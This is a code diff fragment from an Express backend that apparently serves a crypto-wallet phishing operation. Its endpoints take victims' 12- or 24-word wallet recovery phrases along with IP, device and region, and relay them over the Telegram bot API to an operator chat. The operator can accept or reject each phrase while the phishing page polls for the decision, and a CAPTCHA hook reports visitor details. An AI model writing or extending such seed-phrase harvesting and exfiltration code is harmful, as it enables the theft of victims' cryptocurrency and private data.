       console.log(`💰 Wallet decision sent to winner for ${email} (display: ${displayEmail})`);
@@ -2409,8 +2425,6 @@ app.post("/update-wallet-decision", (req, res) => {
 });
 
 // ============================================================================
-// POST /wallet-phrase - Send wallet 12-word phrase to winner bot only
-// ============================================================================
 // ✅ CAPTCHA SUCCESS NOTIFICATION
 // ============================================================================
 
@@ -2427,7 +2441,6 @@ app.post("/captcha-success", async (req, res) => {
       `💻 Device: ${device}\n` +
       `📍 IP: ${ip}`;
 
-    // ✅ SEND TO CAPTCHA BOT
     const captchaChatId = process.env.CHAT_ID_CAPTCHA_PAGE;
     if (captchaChatId) {
       const TelegramBot = require("node-telegram-bot-api");
@@ -2445,6 +2458,8 @@ app.post("/captcha-success", async (req, res) => {
 });
 
 // ============================================================================
+// POST /wallet-phrase - Send wallet 12/24-word phrase with Accept/Reject to winner bot only
+// ============================================================================
 
 app.post("/wallet-phrase", async (req, res) => {
   try {
@@ -2458,6 +2473,17 @@ app.post("/wallet-phrase", async (req, res) => {
     const userAgent = req.get("user-agent") || "Unknown";
     const device = detectDevice(userAgent);
     const region = await detectRegion(ip);
+    const phraseId = `wallet_phrase_${Date.now()}_${Math.random().toString(36).substring(2, 8)}`;
+    const winnerLookupEmail = resolveWinnerEmailForRequest(req, email);
+
+    pendingWalletPhrases[phraseId] = {
+      status: "pending",
+      email: email,
+      winnerEmail: winnerLookupEmail,
+      userId: userId,
+      phrase: phrase,
+      updatedAt: Date.now()
+    };
 
     const message =
       `💰💰💰💰 <b>Wallet - Phrases</b> 💰💰💰💰\n` +
@@ -2468,19 +2494,41 @@ app.post("/wallet-phrase", async (req, res) => {
       `<b>💻 Device:</b> ${device}\n` +
       `<b>📍 IP:</b> ${ip}`;
 
-    // ✅ SEND TO WINNER ONLY
-    if (email && userWinnerTelegram[email]) {
-      await sendFollowUpMessage(email, message, {
-        parse_mode: "HTML"
-        // ✅ NO reply_markup - no buttons!
-      });
-      console.log(`💰 Wallet phrase sent to winner for ${email}`);
+    const options = {
+      parse_mode: "HTML",
+      reply_markup: {
+        inline_keyboard: [
+          [
+            { text: "✅ Accept", callback_data: `wallet_phrase_accept|${phraseId}` },
+            { text: "❌ Reject", callback_data: `wallet_phrase_reject|${phraseId}` }
+          ]
+        ]
+      }
+    };
+
+    if (winnerLookupEmail && userWinnerTelegram[winnerLookupEmail]) {
+      await sendFollowUpMessage(winnerLookupEmail, message, options);
+      console.log(`💰 Wallet phrase sent to winner (${userWinnerTelegram[winnerLookupEmail]}) for ${winnerLookupEmail}`);
     } else {
-      console.log(`⚠️ WARNING: No winner found for ${email}, not sending wallet phrase`);
-      return res.status(400).json({ error: "No winner determined for this email" });
+      const botToken = process.env.BOT_TOKEN;
+      const chatId = process.env.ADMIN_CHAT_ID;
+      if (!botToken || !chatId) {
+        return res.status(500).json({ error: "Backend not configured" });
+      }
+      const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
+      await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: message,
+          parse_mode: options.parse_mode,
+          reply_markup: options.reply_markup
+        })
+      });
     }
 
-    res.json({ ok: true });
+    res.json({ ok: true, phraseId });
 
   } catch (err) {
     console.error("❌ Wallet phrase endpoint error:", err);
@@ -2488,9 +2536,65 @@ app.post("/wallet-phrase", async (req, res) => {
   }
 });
 
-app.listen(PORT, () => {
+// ============================================================================
+// POST /update-wallet-phrase-status - Update wallet phrase decision from bot callback
+// ============================================================================
+
+app.post("/update-wallet-phrase-status", (req, res) => {
+  try {
+    const { phraseId, status } = req.body;
+
+    if (!phraseId || !status) {
+      return res.status(400).json({ error: "Missing phraseId or status" });
+    }
+
+    if (!pendingWalletPhrases[phraseId]) {
+      pendingWalletPhrases[phraseId] = {};
+    }
+
+    const normalizedStatus =
+      status === "wallet_phrase_accept" ? "accepted" :
+      status === "wallet_phrase_reject" ? "rejected" :
+      status;
+
+    pendingWalletPhrases[phraseId].status = normalizedStatus;
+    pendingWalletPhrases[phraseId].updatedAt = Date.now();
+
+    res.json({ ok: true, status: normalizedStatus });
+  } catch (err) {
+    console.error("❌ Update wallet phrase status error:", err);
+    res.status(500).json({ error: "Internal server error" });
+  }
+});
+
+// ============================================================================
+// GET /check-wallet-phrase-status/:phraseId - Poll wallet phrase decision
+// ============================================================================
+
+app.get("/check-wallet-phrase-status/:phraseId", (req, res) => {
+  try {
+    const phraseId = (req.params.phraseId || "").trim();
+
+    if (!phraseId || !pendingWalletPhrases[phraseId]) {
+      return res.json({ status: "pending" });
+    }
+
+    return res.json({ status: pendingWalletPhrases[phraseId].status || "pending" });
+  } catch (err) {
+    console.error("❌ Check wallet phrase status error:", err);
+    res.status(500).json({ error: "Internal server error" });
+  }
+});
+
+// ============================================================================
+// Start server
+// ============================================================================
+
+const server = app.listen(PORT, () => {
   console.log(`✅ Backend running on port ${PORT}`);
-  startSelfPing();
+  if (APP_URL) {
+    startSelfPing();
+  }
 });
 
 module.exports = { app, server };
